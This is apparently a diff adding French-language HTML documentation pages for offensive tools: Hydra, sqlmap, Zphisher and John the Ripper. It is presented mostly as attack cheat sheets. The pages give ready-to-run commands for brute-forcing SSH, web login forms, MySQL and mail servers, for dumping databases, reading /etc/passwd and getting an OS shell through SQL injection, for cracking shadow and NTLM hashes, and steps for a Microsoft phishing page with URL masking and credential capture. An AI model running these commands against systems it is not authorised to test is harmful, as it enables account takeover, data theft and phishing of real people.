+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Attaque Mass-Brute Force SSH (avec listes)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Teste une liste d'utilisateurs et une liste de mots de passe sur un serveur SSH distant.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ hydra</span> -L users.txt -P passwords.txt -t 16 <span class="text-yellow-400">ssh://[target_ip]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Bruteforce de formulaires HTTP-POST (le plus dangereux)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Permet de bruteforcer un formulaire de connexion HTTP en simulant une soumission de données d'authentification.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ hydra</span> -L u.txt -P p.txt <span class="text-yellow-400">target_ip</span> http-post-form <span class="text-yellow-400">'/login.php:user=^USER^&pass=^PASS^:Login failed'</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Test de Force Brute sur la base de données MySQL</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Attaque un service de base de données MySQL pour obtenir des accès administratifs.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ hydra</span> -L users.txt -P passwords.txt <span class="text-yellow-400">mysql://[target_ip]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Attaque par injection de Shell (Rexec)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Hydra peut cibler des services comme Rexec pour y injecter et exécuter des commandes.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ hydra</span> -l root -P passwords.txt <span class="text-yellow-400">rexec://[target_ip]</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Test contre des serveurs d'email (SMTP/POP3)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Permet de compromettre des comptes d'e-mail via un bruteforce intensif des protocoles de messagerie.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ hydra</span> -L users.txt -P passwords.txt -t 10 <span class="text-yellow-400">pop3s://[target_ip]</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script id="doc-sqlmap-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">sqlmap - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Exploitation Automatisée d'Injection SQL)</h2>
+            <p class="text-lg text-gray-400 mb-4">sqlmap automatise le processus de détection et d'exploitation des vulnérabilités d'injection SQL, permettant d'extraire des données et d'accéder au système d'exploitation.</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Installation via le gestionnaire de paquets ou depuis GitHub :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install sqlmap -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Installation depuis GitHub (toutes distributions)</span><br>
+                    <span class="text-green-400">$ git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git sqlmap-dev</span><br>
+                    <span class="text-green-400">$ cd sqlmap-dev</span><br>
+                    <span class="text-green-400">$ python sqlmap.py</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Arch Linux</span><br>
+                    <span class="text-green-400">$ sudo pacman -S sqlmap</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de sqlmap</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commande pour lancer sqlmap :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-green-400">$ python sqlmap.py -u "URL_CIBLE"</span><br>
+                    <span class="text-gray-500"># ou simplement : sqlmap -u "URL_CIBLE"</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Commandes d'Exploitation Essentielles</h2>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Dump complet de toutes les données</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Extrait absolument toutes les données des tables de toutes les bases de données.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ python sqlmap.py</span> -u <span class="text-yellow-400">"http://[IP_CIBLE]/page.php?id=1"</span> --dump-all
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Accès au système de fichiers sous-jacent</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Permet de lire des fichiers sensibles du système d'exploitation de la base de données.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ python sqlmap.py</span> -u <span class="text-yellow-400">"URL_CIBLE"</span> --file-read <span class="text-yellow-400">/etc/passwd</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Extraction des hachages de mots de passe SGBD</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Extrait les noms d'utilisateurs et les hachages de mots de passe des administrateurs de la base de données.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ python sqlmap.py</span> -u <span class="text-yellow-400">"URL_CIBLE"</span> --users --passwords
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Exécution de commandes arbitraires du SGBD</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Tente d'obtenir un shell interactif pour exécuter des commandes du système d'exploitation sur le serveur distant.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ python sqlmap.py</span> -u <span class="text-yellow-400">"URL_CIBLE"</span> --os-shell
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Énumération des bases de données disponibles</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Liste toutes les bases de données présentes sur le serveur cible.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ python sqlmap.py</span> -u <span class="text-yellow-400">"URL_CIBLE"</span> --dbs
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script id="doc-zphisher-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">Zphisher - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Création et Distribution de Pages d'Hameçonnage)</h2>
+            <p class="text-lg text-gray-400 mb-4">Zphisher est conçu pour faciliter la simulation d'attaques d'hameçonnage (phishing) en générant des pages de connexion factices pour capturer les identifiants d'utilisateurs.</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Installation depuis GitHub (recommandé) :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Cloner le dépôt GitHub</span><br>
+                    <span class="text-green-400">$ git clone https://github.com/htr-tech/zphisher.git</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Accéder au répertoire</span><br>
+                    <span class="text-green-400">$ cd zphisher</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Rendre le script exécutable</span><br>
+                    <span class="text-green-400">$ chmod +x zphisher.sh</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Lancer l'outil</span><br>
+                    <span class="text-green-400">$ ./zphisher.sh</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de Zphisher</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commande pour lancer Zphisher :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-green-400">$ cd zphisher</span><br>
+                    <span class="text-green-400">$ ./zphisher.sh</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Commandes de Simulation Essentielles</h2>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Lancement de la simulation via Ngrok (Exposition Publique)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Lance l'outil et utilise le service Ngrok pour exposer la page de phishing sur Internet.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ ./zphisher.sh</span><br>
+                        <span class="text-gray-500"># Sélectionner l'option Ngrok dans le menu</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Simulation de page d'authentification Microsoft</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Simule une page d'authentification Microsoft, souvent ciblée dans les attaques professionnelles.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-gray-500"># Après le lancement, sélectionner :</span><br>
+                        <span class="text-yellow-400">Option 18 (Microsoft)</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Utilisation de l'outil de masquage d'URL (URL Masking)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Permet de masquer la véritable URL de la page de phishing par une URL d'apparence légitime.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-gray-500"># Utiliser l'option URL Masking lors de la configuration</span><br>
+                        <span class="text-yellow-400">Enable URL masking feature</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Utilisation de la redirection après connexion</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Redirige la victime vers le site réel après la capture des identifiants pour masquer l'attaque.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-gray-500"># S'assurer que l'option de redirection est active</span><br>
+                        <span class="text-yellow-400">Redirect to legitimate site: Yes</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Capture en temps réel des identifiants</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Le processus de base : affichage direct dans le terminal des identifiants entrés par la cible.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-gray-500"># Attendre le message dans le terminal :</span><br>
+                        <span class="text-yellow-400">[+] Logins Found!</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
+
+    <script id="doc-john-content" type="text/template">
+        <div class="flex items-center space-x-4 mb-8 border-b border-gray-800 pb-4">
+            <i class="ri-ruler-line text-primary text-4xl"></i>
+            <h1 class="text-4xl font-bold text-white">John the Ripper (JtR) - Documentation Détaillée</h1>
+        </div>
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-primary mb-4">Fonctionnalité (Cassage de Mots de Passe / Dictionnaire et Force Brute)</h2>
+            <p class="text-lg text-gray-400 mb-4">John the Ripper est un outil conçu pour effectuer des attaques par dictionnaire ou par force brute contre des hachages de mots de passe.</p>
+        </section>
+        
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Installation sur Linux</h2>
+            <div class="bg-gray-800 p-6 rounded-xl border border-gray-700 mb-8">
+                <h3 class="text-xl font-semibold text-primary mb-3">Commandes d'installation</h3>
+                <p class="text-gray-400 mb-4 text-sm">Installation via le gestionnaire de paquets de votre distribution Linux :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Debian/Ubuntu/Kali</span><br>
+                    <span class="text-green-400">$ sudo apt update && sudo apt install john -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono mb-2">
+                    <span class="text-gray-500"># Red Hat/Fedora/CentOS</span><br>
+                    <span class="text-green-400">$ sudo dnf install john -y</span>
+                </div>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-gray-500"># Arch Linux</span><br>
+                    <span class="text-green-400">$ sudo pacman -S john</span>
+                </div>
+            </div>
+            
+            <div class="bg-gray-800 p-6 rounded-xl border border-green-700">
+                <h3 class="text-xl font-semibold text-green-400 mb-3">🚀 Lancement de John the Ripper</h3>
+                <p class="text-gray-400 mb-4 text-sm">Commande pour lancer John the Ripper :</p>
+                <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                    <span class="text-green-400">$ john [options] [fichier_hashes]</span><br>
+                    <span class="text-gray-500"># Exemple : john --wordlist=rockyou.txt hashes.txt</span>
+                </div>
+            </div>
+        </section>
+
+        <section class="mb-12">
+            <h2 class="text-3xl font-bold text-secondary mb-6">Commandes d'Attaque Essentielles</h2>
+            <div class="space-y-8">
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">1. Attaque par Dictionnaire (mode le plus efficace)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Utilise une liste de mots de passe pour un cassage rapide des mots de passe faibles.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ john</span> --wordlist=/path/to/wordlist.txt hashes.txt
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">2. Attaque par Force Brute (Mode Single)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Utilise les informations du fichier passwd pour créer des mots de passe basés sur ces données.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ john</span> --single <span class="text-yellow-400">/etc/shadow</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">3. Force Brute Complète sur un format précis</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Tente toutes les combinaisons de caractères pour une longueur donnée sur un format de hachage spécifique.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ john</span> --format=krb5pa-sha1 --rules --incremental <span class="text-yellow-400">hashes.txt</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">4. Utilisation du mode Incremental (très intensif)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Le mode incremental personnalise l'attaque par force brute en se basant sur la structure des mots de passe.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ john</span> --incremental=alnum <span class="text-yellow-400">hashes.txt</span>
+                    </div>
+                </div>
+                <div class="bg-gray-800 p-6 rounded-xl border border-gray-700">
+                    <h3 class="text-xl font-semibold text-primary mb-3">5. Cassage de hachages Windows (NTLM)</h3>
+                    <p class="text-gray-400 mb-4 text-sm">Cassage des hachages NTLM généralement extraits des fichiers SAM ou du dump LSASS.</p>
+                    <div class="bg-gray-950 p-3 rounded text-primary text-sm font-mono">
+                        <span class="text-green-400">$ john</span> --format=NT <span class="text-yellow-400">ntlm_hashes.txt</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </script>
